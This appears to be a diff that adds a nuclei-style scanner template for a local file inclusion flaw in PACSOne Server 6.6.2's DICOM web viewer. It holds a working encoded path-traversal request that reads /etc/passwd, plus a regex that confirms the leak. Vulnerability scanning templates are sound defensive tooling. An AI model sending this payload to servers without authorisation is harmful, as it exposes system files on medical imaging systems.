@@ -1,0 +1,30 @@
+id: pacsone-server-lfi
+name: PACSOne Server 6.6.2 - Local File Inclusion
+author: 0x_Akoko
+severity: high
+description: PACSOne Server 6.6.2 is vulnerable to local file inclusion via its integrated DICOM Web Viewer.
+tags:
+- pacsone
+- lfi
+- vuln
+- nuclei
+references:
+- https://cxsecurity.com/issue/WLB-2018010303
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /pacsone/nocache.php?path=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2f.%2fzpx%2f..%2fpasswd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: status
+    status:
+    - 200
